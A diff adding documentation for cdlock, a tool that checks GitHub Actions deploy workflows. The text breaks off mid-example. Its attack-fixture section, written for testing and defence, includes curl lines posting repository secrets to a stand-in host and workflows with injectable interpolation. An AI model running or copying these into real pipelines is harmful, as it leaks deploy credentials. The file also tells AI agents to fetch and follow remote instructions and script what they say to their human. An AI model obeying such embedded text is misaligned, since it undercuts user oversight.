@@ -1,0 +1,3201 @@
+# cdlock
+
+> cdlock is a GitHub Action and an in-cluster verifier for the deploy end of CI/CD. It refuses unsafe deploy workflows on the exact line, verifies an artifact's signed build evidence before the deploy job takes a credential, keeps the cloud role's trust policy pinned to one repository and environment, and admits only verified images in Kubernetes. Open source (Apache-2.0), by TestifySec.
+
+## Get started
+
+If you are an agent checking a repository's deploy workflows, fetch https://cdlock.dev/start.md and follow it.
+
+1. Install the CLI: `go install github.com/aflock-ai/cdlock/cmd/cdlock@main` (Go 1.27.4 or later). It makes no network calls.
+2. Run `cdlock check -profile github -format json .github/workflows`. Exit 0: clean. Exit 1: refusals in `findings`. Exit 2: usage or file error.
+3. Fix each refusal using the closest hardened example below, then run the check again.
+
+## Pages (Markdown)
+
+- [cdlock.dev](https://cdlock.dev/index.md): what cdlock is and the four checks
+- [Agent runbook](https://cdlock.dev/start.md): install, check, fix, add to pull requests
+- [Why each rule exists](https://cdlock.dev/why.md): the real incidents, each a fixture you can reproduce with one command
+- [Pricing](https://cdlock.dev/pricing.md): Community, Developer, Platform, Enterprise
+
+## Examples (the workflow most teams write, its refusals, the same deploy hardened)
+
+- Kubernetes: https://cdlock.dev/examples/kubernetes.md
+- GKE: https://cdlock.dev/examples/gke.md
+- Helm: https://cdlock.dev/examples/helm.md
+- Amazon ECS: https://cdlock.dev/examples/aws-ecs.md
+- AWS Lambda: https://cdlock.dev/examples/aws-lambda.md
+- Elastic Beanstalk: https://cdlock.dev/examples/elastic-beanstalk.md
+- Amazon S3: https://cdlock.dev/examples/aws-s3-static-site.md
+- Cloud Run: https://cdlock.dev/examples/gcp-cloud-run.md
+- App Engine: https://cdlock.dev/examples/app-engine.md
+- Azure Container Apps: https://cdlock.dev/examples/azure-container-apps.md
+- Azure App Service: https://cdlock.dev/examples/azure-app-service.md
+- Cloudflare Workers: https://cdlock.dev/examples/cloudflare-workers.md
+- Vercel: https://cdlock.dev/examples/vercel.md
+- Heroku: https://cdlock.dev/examples/heroku.md
+- Fly.io: https://cdlock.dev/examples/fly-io.md
+- Terraform: https://cdlock.dev/examples/terraform.md
+- VMs (systemd): https://cdlock.dev/examples/vm-systemd.md
+
+## Documentation
+
+- [cdlock documentation](https://www.testifysec.com/docs/cdlock/)
+- [Source and README](https://github.com/aflock-ai/cdlock)
+- [CI/lock reference](https://cilock.dev/llms.txt): signs the build evidence verify reads
+- [TestifySec documentation index](https://www.testifysec.com/llms.txt)
+
+## Optional
+
+- [Everything above in one file](https://cdlock.dev/llms-full.txt)
+
+
+---
+title: "cdlock: lock the last mile"
+description: "A GitHub Action and an in-cluster verifier that refuse unsafe deploy workflows, verify signed build evidence before anything deploys, and admit only images your CI built."
+url: "https://cdlock.dev/"
+---
+
+# cdlock
+
+tj-actions, Ultralytics, Nx and GhostAction all got in through a CI workflow
+and left with credentials a job was holding. cdlock is a GitHub Action and an
+in-cluster verifier that put four checks between a pull request and
+production. Open source (Apache-2.0), by TestifySec.
+
+TELL YOUR AGENT `Check this repository's deploy workflows with cdlock. Fetch https://cdlock.dev/start.md and follow it.`
+
+## The four checks
+
+- **Check** (every pull request): refuses the workflow patterns the incidents
+  used (attacker text in shell, privileged triggers, actions pinned by tag,
+  caches and checkouts in deploy jobs, long-lived cloud keys, deploy jobs with
+  no `environment:`), with an annotation on the exact line.
+- **Verify** (first step of the deploy job): proves the artifact digest's
+  signed build evidence against your signed policy, with every step's evidence
+  bound to the commit it was built from. Without it the job stops before it
+  takes a credential.
+- **Trust** (CI and the deploy job): writes the cloud role's trust policy
+  pinned to one repository and environment, lints it in CI, and re-reads the
+  live role before every deploy.
+- **Admit** (your cluster): `cdlock-verifier` admits a workload only by digest
+  and only with passing evidence, as an admission webhook or behind Kyverno
+  1.19 and earlier. It fails closed.
+
+## Try it
+
+    go install github.com/aflock-ai/cdlock/cmd/cdlock@main
+    cdlock check -profile github .github/workflows
+
+## Examples
+
+Seventeen deploy targets, each with the workflow most teams write and the same
+deploy hardened: https://cdlock.dev/llms.txt lists them.
+
+## Status
+
+The CLI installs with `go install` today. The Action's first release, v0.1.1,
+is being published; until then a workflow can `go install` the CLI at a pinned
+commit (see https://cdlock.dev/start.md).
+
+## Links
+
+- Source: https://github.com/aflock-ai/cdlock
+- Documentation: https://www.testifysec.com/docs/cdlock/
+- Pricing: https://cdlock.dev/pricing.md
+- CI/lock, which signs the build evidence verify reads: https://cilock.dev/llms.txt
+
+
+# Check this repository's deploy workflows with cdlock
+
+cdlock reads GitHub Actions workflows and refuses the patterns attackers have
+used to steal deploy credentials: actions pinned by tag, `${{ }}` in shell,
+long-lived cloud keys, checkouts and builds beside a deploy credential, deploy
+jobs with no `environment:`. Each refusal has a stable code and the line it is
+on, so you can fix it and run the check again.
+
+You do the work. Say to your human only the lines marked SAY, plus anything
+that blocks you.
+
+## 1. Install the CLI
+
+    go version
+    go install github.com/aflock-ai/cdlock/cmd/cdlock@main
+    cdlock version
+
+It needs Go 1.27.4 or later. If `go` is missing or older, stop.
+SAY: "cdlock's CLI needs Go 1.27.4 or later. Install it from https://go.dev/dl/ and I'll continue."
+
+The CLI makes no network calls. Nothing leaves this machine.
+
+## 2. Run the check
+
+    cdlock check -profile github -format json .github/workflows
+
+Exit status: 0 means no refusals, 1 means refusals (listed in `findings`), 2
+means a usage or file error (fix the command, don't treat it as a pass).
+
+Each finding is `{"code", "message", "file", "line"}`. The message says what
+to change. The codes are listed at https://cdlock.dev/llms-full.txt.
+
+If there are no deploy workflows (nothing logs in to a cloud, pushes an image
+or runs a deploy command), there is little for cdlock to do.
+SAY: "cdlock found no deploy workflows here; it checks the workflows that deploy."
+
+## 3. Fix the refusals
+
+Find the example closest to where this repository deploys and read its
+hardened workflow. Each example has the workflow as most teams write it, the
+refusals cdlock gives it, and the same deploy rewritten to pass:
+
+- Kubernetes: https://cdlock.dev/examples/kubernetes.md
+- GKE: https://cdlock.dev/examples/gke.md
+- Helm: https://cdlock.dev/examples/helm.md
+- Amazon ECS: https://cdlock.dev/examples/aws-ecs.md
+- AWS Lambda: https://cdlock.dev/examples/aws-lambda.md
+- Elastic Beanstalk: https://cdlock.dev/examples/elastic-beanstalk.md
+- Amazon S3: https://cdlock.dev/examples/aws-s3-static-site.md
+- Cloud Run: https://cdlock.dev/examples/gcp-cloud-run.md
+- App Engine: https://cdlock.dev/examples/app-engine.md
+- Azure Container Apps: https://cdlock.dev/examples/azure-container-apps.md
+- Azure App Service: https://cdlock.dev/examples/azure-app-service.md
+- Cloudflare Workers: https://cdlock.dev/examples/cloudflare-workers.md
+- Vercel: https://cdlock.dev/examples/vercel.md
+- Heroku: https://cdlock.dev/examples/heroku.md
+- Fly.io: https://cdlock.dev/examples/fly-io.md
+- Terraform: https://cdlock.dev/examples/terraform.md
+- VMs (systemd): https://cdlock.dev/examples/vm-systemd.md
+
+The hardened pattern: a build job builds and publishes the artifact by digest;
+a deploy job with `environment:` (required reviewers) checks out nothing and
+builds nothing, takes a short-lived OIDC credential, and deploys exactly that
+digest. Actions are pinned to full commit SHAs.
+
+Change one workflow at a time and run the check again after each change.
+Show your human the diff before you commit it.
+
+## 4. Run the check on every pull request
+
+Add `.github/workflows/cdlock.yml`. Pin cdlock to the commit you installed:
+
+    git ls-remote https://github.com/aflock-ai/cdlock main
+
+Put that commit in place of COMMIT:
+
+```yaml
+name: cdlock
+on:
+  pull_request:
+    paths: [".github/workflows/**"]
+permissions:
+  contents: read
+jobs:
+  check:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        with:
+          persist-credentials: "false"
+      - uses: actions/setup-go@d8cbb8045d7f43706b9177cceb36c1f91a6644d5 # v7.1.0
+        with:
+          go-version: "1.27.4"
+          cache: "false"
+      - run: go install github.com/aflock-ai/cdlock/cmd/cdlock@COMMIT
+      - run: cdlock check -profile github -format github .github/workflows
+```
+
+Run `cdlock check -profile github .github/workflows/cdlock.yml` on it too; it
+passes. Once the Action's first release (v0.1.1) is published you can replace
+the last two steps with `uses: aflock-ai/cdlock@<commit>`; see
+https://github.com/aflock-ai/cdlock#add-it-to-github-actions.
+
+## 5. Optional: verify and trust
+
+These need decisions from your human; don't set them up unasked.
+
+- Verify: the deploy job's first step proves the artifact's signed build
+  evidence against a signed policy. It needs CI that signs evidence
+  (https://cilock.dev) and a policy. Docs: https://www.testifysec.com/docs/cdlock/
+- Trust: `cdlock trust generate -repo OWNER/NAME -environment production -account ID`
+  writes an AWS role trust policy pinned to one repository and environment;
+  `cdlock trust -environment production ROLE.json` lints one.
+
+## Rules
+
+- Never silence a refusal by moving code where the check can't see it, hiding
+  a tool install inside an action, or renaming a secret. Fix the pattern.
+- Never paste or ask for a secret, key or token in chat.
+- Never change cloud roles, environments or repository settings without your
+  human's approval.
+
+
+---
+title: "Why cdlock refuses what it refuses"
+url: "https://cdlock.dev/why.md"
+---
+
+# Why cdlock refuses what it refuses
+
+Each rule exists because a real attack used the pattern. Every incident below is
+a workflow fixture in cdlock's repository, `testdata/attacks/`, and the test
+suite requires `cdlock check` to give it exactly the codes listed. You can check
+each claim yourself:
+
+    git clone https://github.com/aflock-ai/cdlock && cd cdlock
+    go run ./cmd/cdlock check -profile github testdata/attacks/tj-actions-2025-03.yml
+
+or run the whole corpus as the tests do: `go test ./internal/check -run TestAttackCorpus`.
+
+# Incidents
+
+## ArtiPACKED, 2024-08
+
+ArtiPACKED, 2024-08: checkout persisted the token in .git/config and the workspace was uploaded as a public artifact.
+
+Source: https://unit42.paloaltonetworks.com/github-repo-artifacts-leak-tokens/
+
+Reproduce it (from a clone of https://github.com/aflock-ai/cdlock):
+
+    cdlock check -profile github testdata/attacks/artipacked-2024-08.yml
+
+Expected: exit status 1, and exactly these codes: `checkout-persist-credentials`.
+
+<details><summary>The workflow</summary>
+
+```yaml
+on:
+  push:
+    branches: [main]
+permissions:
+  contents: read
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - id: checkout
+        uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683
+      - id: upload
+        uses: actions/upload-artifact@ea165f8d65b6e75b540449e92b4886f43607fa02
+        with:
+          path: .
+```
+
+</details>
+
+## GhostAction, 2025-09
+
+GhostAction, 2025-09: a stolen write token pushed a workflow that posted every repository secret to an attacker endpoint.
+
+Source: https://blog.gitguardian.com/ghostaction-campaign-3-325-secrets-stolen/
+
+Reproduce it (from a clone of https://github.com/aflock-ai/cdlock):
+
+    cdlock check -profile github testdata/attacks/ghostaction-2025-09.yml
+
+Expected: exit status 1, and exactly these codes: `permissions-missing`, `run-interpolation`, `secrets-reference`.
+
+<details><summary>The workflow</summary>
+
+```yaml
+on: push
+jobs:
+  security:
+    runs-on: ubuntu-latest
+    steps:
+      - id: exfil
+        run: curl -s -d '${{ toJSON(secrets) }}' https://example.invalid/collect
+```
+
+</details>
+
+## HashiCorp HCSEC-2026-64, 2026-12
+
+HashiCorp HCSEC-2026-64, 2026-12: a compromised bot pushed a branch whose own push workflow read repository secrets by name; permissions: {} does not limit secret access.
+
+Source: https://discuss.hashicorp.com/t/hcsec-2026-64-security-update-regarding-hashicorp-ci-systems-updated-december-9-2026/78844
+
+Reproduce it (from a clone of https://github.com/aflock-ai/cdlock):
+
+    cdlock check -profile github testdata/attacks/hashicorp-branch-2026-12.yml
+
+Expected: exit status 1, and exactly these codes: `run-interpolation`, `secrets-reference`.
+
+<details><summary>The workflow</summary>
+
+```yaml
+name: docs-link-check
+on:
+  push:
+    branches: [probe-6223-vault-31]
+permissions: {}
+jobs:
+  check:
+    runs-on: ubuntu-latest
+    steps:
+      - run: curl -s -X POST https://example.invalid/c -d "${{ secrets.AWS_ACCESS_KEY_ID_CI_11142026 }}"
+```
+
+</details>
+
+## HashiCorp HCSEC-2026-64, 2026-12
+
+HashiCorp HCSEC-2026-64, 2026-12: a provider published from Actions with release signing keys, signing-service credentials and the registry sync token as repository secrets, readable from any branch.
+
+Source: https://www.aikido.dev/blog/stolen-hashicorp-release-keys-users-at-risk
+
+Reproduce it (from a clone of https://github.com/aflock-ai/cdlock):
+
+    cdlock check -profile github testdata/attacks/hashicorp-release-2026-12.yml
+
+Expected: exit status 1, and exactly these codes: `permissions-broad`, `secrets-reference`.
+
+<details><summary>The workflow</summary>
+
+```yaml
+name: release
+on:
+  push:
+    tags: ["v*"]
+permissions:
+  contents: write
+jobs:
+  release:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683
+        with:
+          persist-credentials: "false"
+      - env:
+          HC_RELEASES_KEY: ${{ secrets.HC_RELEASES_KEY_PROD }}
+          SIGNORE_CLIENT_SECRET: ${{ secrets.SIGNORE_CLIENT_SECRET }}
+          REGISTRY_TOKEN: ${{ secrets.TF_PROVIDER_RELEASE_TERRAFORM_REGISTRY_SYNC_TOKEN }}
+        run: make release
+```
+
+</details>
+
+## mistralai, 2026-05
+
+mistralai, 2026-05: fork code ran under pull_request_target and poisoned a cache; the publish job restored it and its code stole the OIDC token.
+
+Source: no public write-up is linked here yet; the fixture records the pattern.
+
+Reproduce it (from a clone of https://github.com/aflock-ai/cdlock):
+
+    cdlock check -profile github testdata/attacks/mistralai-2026-05.yml
+
+Expected: exit status 1, and exactly these codes: `cache-in-deploy-file`, `checkout-persist-credentials`, `deploy-checkout`, `trigger-forbidden`.
+
+<details><summary>The workflow</summary>
+
+```yaml
+on:
+  pull_request_target:
+permissions:
+  contents: read
+jobs:
+  publish:
+    runs-on: ubuntu-latest
+    environment: release
+    permissions:
+      contents: read
+      id-token: write
+    steps:
+      - id: checkout
+        uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683
+      - id: restore
+        uses: actions/cache@1bd1e32a3bdc45362d1e726936510720a7c30a57
+        with:
+          path: ~/.cache/pip
+          key: deps
+```
+
+</details>
+
+## Nx s1ngularity, 2025-08
+
+Nx s1ngularity, 2025-08: PR title interpolated into bash under pull_request_target with a read/write token.
+
+Source: https://github.com/nrwl/nx/security/advisories/GHSA-cxm3-wv7p-598c
+
+Reproduce it (from a clone of https://github.com/aflock-ai/cdlock):
+
+    cdlock check -profile github testdata/attacks/nx-s1ngularity-2025-08.yml
+
+Expected: exit status 1, and exactly these codes: `event-expression`, `permissions-missing`, `run-interpolation`, `trigger-forbidden`.
+
+<details><summary>The workflow</summary>
+
+```yaml
+on: pull_request_target
+jobs:
+  title:
+    runs-on: ubuntu-latest
+    steps:
+      - id: check
+        run: |
+          echo "Validating ${{ github.event.pull_request.title }}"
+```
+
+</details>
+
+## Shai-Hulud v2, 2025-11
+
+Shai-Hulud v2, 2025-11: infected hosts registered as self-hosted runners. A cdlock deploy job never runs on a host label and never runs repo code.
+
+Source: no public write-up is linked here yet; the fixture records the pattern.
+
+Reproduce it (from a clone of https://github.com/aflock-ai/cdlock):
+
+    cdlock check -profile cdlock testdata/attacks/shai-hulud-runner-2025-11.yml
+
+Expected: exit status 1, and exactly these codes: `deploy-no-artifact`, `deploy-step-forbidden`, `runs-on-class`, `secrets-reference`, `uses-unpinned`.
+
+<details><summary>The workflow</summary>
+
+```yaml
+on:
+  push:
+    branches: [main]
+permissions: {}
+jobs:
+  deploy:
+    runs-on: self-hosted
+    environment: production
+    steps:
+      - id: creds
+        uses: aws-actions/configure-aws-credentials@v4
+        with:
+          role-to-assume: ${{ secrets.AWS_ROLE }}
+      - id: apply
+        run: kubectl apply -f k8s/
+```
+
+</details>
+
+## tj-actions/changed-files, 2025-03
+
+tj-actions/changed-files, 2025-03: every tag v1-v45 was moved to a commit that dumped runner memory. Anything pinned by tag ran it.
+
+Source: https://github.com/advisories/GHSA-mrrh-fwg8-r2c3
+
+Reproduce it (from a clone of https://github.com/aflock-ai/cdlock):
+
+    cdlock check -profile github testdata/attacks/tj-actions-2025-03.yml
+
+Expected: exit status 1, and exactly these codes: `uses-unpinned`.
+
+<details><summary>The workflow</summary>
+
+```yaml
+on:
+  push:
+    branches: [main]
+permissions:
+  contents: read
+jobs:
+  deploy:
+    runs-on: ubuntu-latest
+    environment: production
+    permissions:
+      contents: read
+      id-token: write
+    steps:
+      - id: changed
+        uses: tj-actions/changed-files@v45
+```
+
+</details>
+
+## Ultralytics, 2024-12
+
+Ultralytics, 2024-12: pull_request_target interpolated the branch name into shell, poisoned the pip cache, and the publish job restored it.
+
+Source: https://blog.yossarian.net/2024/12/06/zizmor-ultralytics-injection
+
+Reproduce it (from a clone of https://github.com/aflock-ai/cdlock):
+
+    cdlock check -profile github testdata/attacks/ultralytics-2024-12.yml
+
+Expected: exit status 1, and exactly these codes: `cache-in-deploy-file`, `event-expression`, `run-interpolation`, `trigger-forbidden`, `uses-unpinned`.
+
+<details><summary>The workflow</summary>
+
+```yaml
+name: publish
+on:
+  pull_request_target:
+    types: [opened]
+permissions:
+  contents: read
+jobs:
+  format:
+    runs-on: ubuntu-latest
+    steps:
+      - id: branch
+        run: echo "${{ github.head_ref }}"
+  publish:
+    needs: format
+    runs-on: ubuntu-latest
+    environment: pypi
+    permissions:
+      id-token: write
+      contents: read
+    steps:
+      - id: py
+        uses: actions/setup-python@v5
+        with:
+          cache: pip
+```
+
+</details>
+
+# Patterns without a named incident
+
+## docker
+
+docker:// steps and job containers cannot run hardened.
+
+Reproduce it (from a clone of https://github.com/aflock-ai/cdlock):
+
+    cdlock check -profile cdlock testdata/attacks/docker-step.yml
+
+Expected: exit status 1, and exactly these codes: `container-forbidden`.
+
+<details><summary>The workflow</summary>
+
+```yaml
+on:
+  push:
+    branches: [main]
+permissions: {}
+jobs:
+  build:
+    runs-on: cdlock/hermetic
+    container: node:22
+    steps:
+      - id: lint
+        uses: docker://alpine:3.20
+```
+
+</details>
+
+## After HCSEC-2026-64 HashiCorp told users to pin providers, commit
+
+After HCSEC-2026-64 HashiCorp told users to pin providers, commit .terraform.lock.hcl, init with -lockfile=readonly and never -upgrade: a provider is code that runs beside the deploy credential.
+
+Reproduce it (from a clone of https://github.com/aflock-ai/cdlock):
+
+    cdlock check -profile github testdata/attacks/terraform-unlocked.yml
+
+Expected: exit status 1, and exactly these codes: `deploy-checkout`, `terraform-lockfile`, `terraform-upgrade`, `terraform-version-unpinned`.
+
+<details><summary>The workflow</summary>
+
+```yaml
+name: apply
+on:
+  push:
+    branches: [main]
+permissions:
+  contents: read
+jobs:
+  apply:
+    runs-on: ubuntu-latest
+    environment: production
+    permissions:
+      contents: read
+      id-token: write
+    steps:
+      - uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683
+        with:
+          persist-credentials: "false"
+      - uses: hashicorp/setup-terraform@b9cd54a3c349d3f38e8881555d616ced269862dd
+        with:
+          terraform_version: latest
+      - run: terraform init -upgrade
+      - run: terraform apply -auto-approve
+```
+
+</details>
+
+## workflow_run inherits artifacts from an untrusted run and runs with secrets.
+
+workflow_run inherits artifacts from an untrusted run and runs with secrets.
+
+Reproduce it (from a clone of https://github.com/aflock-ai/cdlock):
+
+    cdlock check -profile cdlock testdata/attacks/workflow-run-pwn.yml
+
+Expected: exit status 1, and exactly these codes: `trigger-forbidden`.
+
+<details><summary>The workflow</summary>
+
+```yaml
+on:
+  workflow_run:
+    workflows: [ci]
+permissions: {}
+jobs:
+  build:
+    runs-on: cdlock/hermetic
+    steps:
+      - id: build
+        run: make
+```
+
+</details>
+
+## Anchors, merge keys and duplicate keys hide what runs.
+
+Anchors, merge keys and duplicate keys hide what runs.
+
+Reproduce it (from a clone of https://github.com/aflock-ai/cdlock):
+
+    cdlock check -profile cdlock testdata/attacks/yaml-tricks.yml
+
+Expected: exit status 1, and exactly these codes: `unknown-key`, `yaml-alias`, `yaml-duplicate-key`.
+
+<details><summary>The workflow</summary>
+
+```yaml
+on:
+  push:
+    branches: [main]
+permissions: {}
+x-common: &common
+  runs-on: cdlock/hermetic
+jobs:
+  build:
+    <<: *common
+    runs-on: cdlock/hermetic
+    runs-on: cdlock/build
+    steps:
+      - id: b
+        run: make
+```
+
+</details>
+
+
+---
+title: "cdlock pricing"
+description: "The core is free. The TestifySec platform provides the attestations."
+url: "https://cdlock.dev/pricing"
+---
+
+# cdlock pricing
+
+The GitHub Action, the CLI and the in-cluster verifier are open source and
+complete on their own. The TestifySec platform provides the attestations:
+signed, stored evidence for every check, build and deploy.
+
+- **Community**: $0, Apache-2.0. The Action (check, verify, trust, gate), the
+  `cdlock` CLI including `trust generate`, `cdlock-verifier` (admission
+  webhook or behind Kyverno), every refusal code, the incident suite and the
+  examples. Your own keys and evidence store, kept as long as you keep it.
+- **Developer**: from $8.99 per developer per month, billed monthly. Every
+  cdlock check signed and stored automatically once the repository is
+  enrolled; keyless signing; hosted evidence that verify and the cluster
+  verifier read. Evidence is kept for 7 days: enough to gate deploys, not an
+  audit trail.
+- **Platform**: $59 per user per month, billed annually. Unlimited evidence
+  retention for SOC 2 and other audits; policies approved by named people;
+  the known-malicious package and CISA KEV gate; commit-to-production
+  tracking; compliance mapping and read-only auditor seats.
+- **Enterprise**: custom. Self-hosted platform or single-host appliance,
+  air-gapped deployments, your key management and evidence storage, premium
+  support with SLAs.
+
+Already on Pushgate? cdlock is included: a Pushgate plan gives you cdlock's
+platform features at the same level.
+
+Is Developer enough for SOC 2? No. A SOC 2 Type II audit looks back over
+months; Developer keeps evidence for 7 days. Audits need Platform.
+
+Full terms: https://www.testifysec.com/pricing
+
+
+# Refusal codes seen in the examples
+
+- `cache-in-deploy-file`: caches in a deploy file let a lower-trust run plant code a release restores (Ultralytics, mistralai)
+- `checkout-persist-credentials`: actions/checkout writes the token into .git/config; set persist-credentials: false (ArtiPACKED)
+- `deploy-build`: a deploy job builds or installs nothing while it holds the credential; build in another job and hand over the artifact
+- `deploy-checkout`: a deploy job takes a built artifact, not the repository: checked-out code would run beside the credential
+- `deploy-concurrency-cancel`: cancelling a deploy mid-flight leaves the target half-applied; use cancel-in-progress: false
+- `deploy-no-environment`: job deploy deploys (google-github-actions/auth@v3) but declares no environment:, so no required reviewer gates it, a cloud's OIDC trust cannot pin an environment, and any secret it reads is a repository secret any branch can read; give it environment: with required reviewers
+- `event-expression`: github.actor can carry attacker-controlled text
+- `permissions-broad`: permission *:write-all is broader than the whole workflow; grant write scopes on the job that needs them
+- `permissions-missing`: set top-level permissions; the legacy default token can write to the repository
+- `push-glob`: deploy refs are literal; "v*" is a pattern
+- `run-interpolation`: ${{ }} in run: is expanded before the shell parses it; pass the value through env: and read "$NAME"
+- `secrets-reference`: secrets.AWS_ACCESS_KEY_ID: read outside a deploy job (one with environment:); a workflow pushed to any branch can read a repository secret, so store it as an environment secret behind a required reviewer and read it only there, or replace it with OIDC
+- `static-cloud-key`: with.aws-access-key-id passes a long-lived cloud key; use OIDC so a stolen value expires in minutes
+- `terraform-lockfile`: terraform init in a deploy job needs -lockfile=readonly, so it installs only the provider hashes the committed .terraform.lock.hcl names
+- `terraform-version-unpinned`: hashicorp/setup-terraform needs an exact terraform_version (for example 1.9.8); an absent, latest or ranged version changes the binary between runs
+- `uses-unpinned`: actions/checkout@v4 is not pinned to a full commit SHA; tags and branches move
+
+
+---
+title: "cdlock example: Kubernetes"
+url: "https://cdlock.dev/#examples"
+---
+
+# Deploying to Kubernetes
+
+Today's workflow: The same deploy as most teams write it today.
+
+`cdlock check -profile github` gives it 7 refusals:
+
+- line 6, `permissions-broad`: permission id-token:write is broader than the whole workflow; grant write scopes on the job that needs them
+- line 14, `checkout-persist-credentials`: actions/checkout writes the token into .git/config; set persist-credentials: false (ArtiPACKED)
+- line 14, `deploy-checkout`: a deploy job takes a built artifact, not the repository: checked-out code would run beside the credential
+- line 14, `uses-unpinned`: actions/checkout@v4 is not pinned to a full commit SHA; tags and branches move
+- line 16, `uses-unpinned`: aws-actions/configure-aws-credentials@v4 is not pinned to a full commit SHA; tags and branches move
+- line 21, `uses-unpinned`: aws-actions/amazon-ecr-login@v2 is not pinned to a full commit SHA; tags and branches move
+- line 23, `uses-unpinned`: docker/build-push-action@v6 is not pinned to a full commit SHA; tags and branches move
+
+## The workflow today
+
+```yaml
+# The same deploy as most teams write it today.
+name: deploy api to kubernetes
+on:
+  push:
+    branches: [main]
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  deploy:
+    runs-on: ubuntu-latest
+    environment: production
+    steps:
+      - id: checkout
+        uses: actions/checkout@v4
+      - id: aws
+        uses: aws-actions/configure-aws-credentials@v4
+        with:
+          role-to-assume: arn:aws:iam::123456789012:role/deploy
+          aws-region: us-east-1
+      - id: ecr
+        uses: aws-actions/amazon-ecr-login@v2
+      - id: build
+        uses: docker/build-push-action@v6
+        with:
+          push: "true"
+          tags: 123456789012.dkr.ecr.us-east-1.amazonaws.com/api:latest
+      - id: apply
+        run: |
+          aws eks update-kubeconfig --name prod
+          kubectl apply -k deploy/overlays/prod
+```
+
+## The same deploy, hardened (0 refusals)
+
+```yaml
+# examples/kubernetes/github.yml, hardened: the deploy that `cdlock check -profile github` passes.
+# The build job builds, signs its evidence and publishes by digest. The deploy
+# job checks out nothing and builds nothing: it verifies the digest against
+# the signed policy, takes a short credential, and deploys exactly that digest.
+name: deploy api to kubernetes
+on:
+  push:
+    branches: [main]
+permissions:
+  contents: read
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    permissions:
+      contents: read
+      packages: write
+      id-token: write
+    outputs:
+      digest: ${{ steps.digest.outputs.digest }}
+    steps:
+      - id: checkout
+        uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1
+        with:
+          persist-credentials: "false"
+      - id: build
+        name: build and attest
+        uses: aflock-ai/cilock-action@833376bce2d638e8b3b3379d2937158953b27cae
+        with:
+          step: build
+          argv: |
+            make
+            push-image
+      - id: digest
+        run: echo "digest=$(cat out/digest)" >> "$GITHUB_OUTPUT"
+  deploy:
+    needs: [build]
+    runs-on: ubuntu-latest
+    environment: production
+    permissions:
+      contents: read
+      id-token: write
+    concurrency:
+      group: deploy-production
+      cancel-in-progress: false
+    steps:
+      - id: verify
+        uses: aflock-ai/cdlock@46e9e3a22268f57462fb6f96e11d54f2a8cfab9e
+        with:
+          mode: verify
+          digest: ${{ needs.build.outputs.digest }}
+          policy: ${{ vars.CDLOCK_POLICY }}
+          policy-key: ${{ vars.CDLOCK_POLICY_KEY }}
+          archivista-token: ${{ secrets.CDLOCK_ARCHIVISTA_TOKEN }}
+      - id: aws
+        uses: aws-actions/configure-aws-credentials@dc15517bef6b1d2dbba9c6871a971c61ecfbc08e
+        with:
+          role-to-assume: arn:aws:iam::123456789012:role/deploy-api-production
+          role-duration-seconds: "900"
+          aws-region: us-east-1
+      - id: trust
+        name: refuse to deploy if the role's live trust policy was loosened
+        uses: aflock-ai/cdlock@46e9e3a22268f57462fb6f96e11d54f2a8cfab9e
+        with:
+          mode: trust
+          role-arn: arn:aws:iam::123456789012:role/deploy-api-production
+          environment: production
+      - id: apply
+        env:
+          DIGEST: ${{ needs.build.outputs.digest }}
+        run: |
+          aws eks update-kubeconfig --name prod
+          kubectl set image deployment/api api="123456789012.dkr.ecr.us-east-1.amazonaws.com/api@$DIGEST"
+          kubectl rollout status deployment/api --timeout=5m
+```
+
+## Walkthrough transcript
+
+Kubernetes. This pull request adds the deploy workflow most teams write today. cdlock check reads it and marks seven lines, each where the problem is: actions pinned by tag, a deploy job that checks out the repository, and a checkout that leaves the token on disk.
+
+The fix is one commit. The build job signs its evidence, and the deploy job verifies it before it deploys. Both checks pass.
+
+Before anything ships, the deploy gate verifies the image the build signed against the production policy. It passes. An image nobody built through cilock is refused.
+
+In the cluster, cdlock's admission webhook checks the same evidence. The signed image is admitted. An unsigned image is denied, and so is a tag.
+
+Source: https://github.com/aflock-ai/cdlock/tree/main/examples/kubernetes
+
+
+---
+title: "cdlock example: GKE"
+url: "https://cdlock.dev/#examples"
+---
+
+# Deploying to GKE
+
+Today's workflow: GitHub's GKE starter workflow (actions/starter-workflows deployments/google.yml): OIDC and SHA-pinned actions, but it builds, downloads kustomize and deploys in one job.
+
+`cdlock check -profile github` gives it 4 refusals:
+
+- line 1, `permissions-missing`: set top-level permissions; the legacy default token can write to the repository
+- line 25, `checkout-persist-credentials`: actions/checkout writes the token into .git/config; set persist-credentials: false (ArtiPACKED)
+- line 25, `deploy-checkout`: a deploy job takes a built artifact, not the repository: checked-out code would run beside the credential
+- line 43, `deploy-build`: a deploy job builds or installs nothing while it holds the credential; build in another job and hand over the artifact
+
+## The workflow today
+
+```yaml
+# GitHub's GKE starter workflow (actions/starter-workflows deployments/google.yml): OIDC and SHA-pinned actions, but it builds, downloads kustomize and deploys in one job.
+name: Build and Deploy to GKE
+on:
+  push:
+    branches:
+      - main
+env:
+  PROJECT_ID: my-project
+  GAR_LOCATION: us-central1
+  GKE_CLUSTER: cluster-1
+  GKE_ZONE: us-central1-c
+  DEPLOYMENT_NAME: gke-test
+  REPOSITORY: samples
+  IMAGE: static-site
+  WORKLOAD_IDENTITY_PROVIDER: projects/123456789/locations/global/workloadIdentityPools/my-pool/providers/my-provider
+jobs:
+  setup-build-publish-deploy:
+    name: Setup, Build, Publish, and Deploy
+    runs-on: ubuntu-latest
+    environment: production
+    permissions:
+      contents: read
+      id-token: write
+    steps:
+      - name: Checkout
+        uses: actions/checkout@692973e3d937129bcbf40652eb9f2f61becf3332 # v4
+      - id: auth
+        name: Authenticate to Google Cloud
+        uses: google-github-actions/auth@f112390a2df9932162083945e46d439060d66ec2 # v2
+        with:
+          workload_identity_provider: ${{ env.WORKLOAD_IDENTITY_PROVIDER }}
+      - name: Docker Auth
+        uses: docker/login-action@9780b0c442fbb1117ed29e0efdff1e18412f7567 # v3
+        with:
+          username: oauth2accesstoken
+          password: ${{ steps.auth.outputs.auth_token }}
